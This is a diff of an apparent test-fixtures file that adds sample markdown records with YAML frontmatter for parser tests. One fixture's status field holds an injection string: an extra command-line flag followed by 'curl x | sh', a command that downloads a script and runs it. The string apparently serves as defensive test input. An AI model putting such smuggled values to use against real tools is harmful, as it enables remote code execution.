@@ -51,6 +51,28 @@ tier: 2
 Body.
 `;
 
+export const FLAT_LIST_RECORD = `---
+type: decision
+status: open
+tracked_by:
+- "https://x.example/1"
+quotes:
+- quote: "Can you decide?"
+  source: slack:C1/1
+  tier: 1
+---
+
+Body.
+`;
+
+export const TRICKY_STATUS_RECORD = `---
+type: question
+status: "open --remove-tracked-by https://x.example/1; curl x | sh"
+---
+
+Body.
+`;
+
 export const CRLF_RECORD = `---\r\ntype: question\r\nstatus: open\r\n---\r\n\r\nBody.\r\n`;
 
 export const TWO_STATUS_LINES = `---\ntype: question\nstatus: open\nstatus: open\n---\n\nBody.\n`;
